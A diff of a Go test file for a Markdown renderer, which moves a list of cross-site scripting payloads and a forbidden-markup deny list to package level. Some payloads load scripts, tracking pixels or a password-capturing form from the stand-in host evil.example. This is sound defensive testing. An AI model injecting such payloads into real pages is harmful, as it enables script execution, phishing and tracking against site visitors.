@@ -30,55 +30,58 @@ func TestRenderFormatsMarkdown(t *testing.T) {
 	}
 }
 
+// attacks are texts that try to smuggle active content onto a page.
+var attacks = []string{
+	`<script>alert(1)</script>`,
+	`<SCRIPT SRC=//evil.example/x.js></SCRIPT>`,
+	"text <script>alert(1)</script> text",
+	`<img src=x onerror=alert(1)>`,
+	`<img src="https://evil.example/pixel.gif">`,
+	`![tracker](https://evil.example/pixel.gif)`,
+	`![x](javascript:alert(1))`,
+	`<iframe src="https://evil.example"></iframe>`,
+	`<object data="x"></object><embed src="x">`,
+	`<svg onload=alert(1)><circle/></svg>`,
+	`<math><mi xlink:href="javascript:alert(1)">x</mi></math>`,
+	`<style>body{display:none}</style>`,
+	`<link rel="stylesheet" href="https://evil.example/x.css">`,
+	`<p style="position:fixed;inset:0">cover</p>`,
+	`<div onclick="alert(1)" class="panel" id="main">x</div>`,
+	`<a href="javascript:alert(1)">x</a>`,
+	`[x](javascript:alert(1))`,
+	`[x](JaVaScRiPt:alert(1))`,
+	"[x](java\tscript:alert(1))",
+	`[x](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)`,
+	`[x](vbscript:msgbox(1))`,
+	`[x](https://example.com "onmouseover=alert(1)")`,
+	`[x](https://example.com/"onmouseover="alert(1))`,
+	`<https://example.com/" onmouseover="alert(1)>`,
+	`<form action="https://evil.example"><input name="password"><button>Sign in</button></form>`,
+	`<meta http-equiv="refresh" content="0;url=https://evil.example">`,
+	`<base href="https://evil.example/">`,
+	`<video src="x" autoplay></video><audio src="x"></audio>`,
+	"<details open ontoggle=alert(1)>x</details>",
+	"```\n</code></pre><script>alert(1)</script>\n```",
+	"<!-- comment --><script>alert(1)</script>",
+	"<scr<script>ipt>alert(1)</scr</script>ipt>",
+	`<a href="https://example.com" target="_top" style="color:red" onfocus=alert(1) autofocus>x</a>`,
+	`<input autofocus onfocus=alert(1)>`,
+	`<button formaction="javascript:alert(1)">x</button>`,
+	"| a |\n|---|\n| <script>alert(1)</script> |",
+}
+
+// Markup that would do something. Escaped text such as "&lt;script" is fine.
+var forbidden = []string{
+	"<script", "<img", "<iframe", "<object", "<embed", "<svg", "<math", "<style", "<link",
+	"<form", "<input", "<button", "<meta", "<base", "<video", "<audio", "<details", "<div",
+	" style=", " class=", " id=", " src=", " onerror", " onload", " onclick", " onfocus",
+	" onmouseover", " ontoggle", " autofocus", " formaction",
+	"javascript:", "vbscript:", "data:text",
+}
+
 // Nothing a visitor types may end up as markup that the browser runs,
 // loads or styles.
 func TestRenderNeverEmitsActiveContent(t *testing.T) {
-	attacks := []string{
-		`<script>alert(1)</script>`,
-		`<SCRIPT SRC=//evil.example/x.js></SCRIPT>`,
-		"text <script>alert(1)</script> text",
-		`<img src=x onerror=alert(1)>`,
-		`<img src="https://evil.example/pixel.gif">`,
-		`![tracker](https://evil.example/pixel.gif)`,
-		`![x](javascript:alert(1))`,
-		`<iframe src="https://evil.example"></iframe>`,
-		`<object data="x"></object><embed src="x">`,
-		`<svg onload=alert(1)><circle/></svg>`,
-		`<math><mi xlink:href="javascript:alert(1)">x</mi></math>`,
-		`<style>body{display:none}</style>`,
-		`<link rel="stylesheet" href="https://evil.example/x.css">`,
-		`<p style="position:fixed;inset:0">cover</p>`,
-		`<div onclick="alert(1)" class="panel" id="main">x</div>`,
-		`<a href="javascript:alert(1)">x</a>`,
-		`[x](javascript:alert(1))`,
-		`[x](JaVaScRiPt:alert(1))`,
-		"[x](java\tscript:alert(1))",
-		`[x](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)`,
-		`[x](vbscript:msgbox(1))`,
-		`[x](https://example.com "onmouseover=alert(1)")`,
-		`[x](https://example.com/"onmouseover="alert(1))`,
-		`<https://example.com/" onmouseover="alert(1)>`,
-		`<form action="https://evil.example"><input name="password"><button>Sign in</button></form>`,
-		`<meta http-equiv="refresh" content="0;url=https://evil.example">`,
-		`<base href="https://evil.example/">`,
-		`<video src="x" autoplay></video><audio src="x"></audio>`,
-		"<details open ontoggle=alert(1)>x</details>",
-		"```\n</code></pre><script>alert(1)</script>\n```",
-		"<!-- comment --><script>alert(1)</script>",
-		"<scr<script>ipt>alert(1)</scr</script>ipt>",
-		`<a href="https://example.com" target="_top" style="color:red" onfocus=alert(1) autofocus>x</a>`,
-		`<input autofocus onfocus=alert(1)>`,
-		`<button formaction="javascript:alert(1)">x</button>`,
-		"| a |\n|---|\n| <script>alert(1)</script> |",
-	}
-	// Markup that would do something. Escaped text such as "&lt;script" is fine.
-	forbidden := []string{
-		"<script", "<img", "<iframe", "<object", "<embed", "<svg", "<math", "<style", "<link",
-		"<form", "<input", "<button", "<meta", "<base", "<video", "<audio", "<details", "<div",
-		" style=", " class=", " id=", " src=", " onerror", " onload", " onclick", " onfocus",
-		" onmouseover", " ontoggle", " autofocus", " formaction",
-		"javascript:", "vbscript:", "data:text",
-	}
 	for _, attack := range attacks {
 		out := Render(attack)
 		lower := strings.ToLower(out)
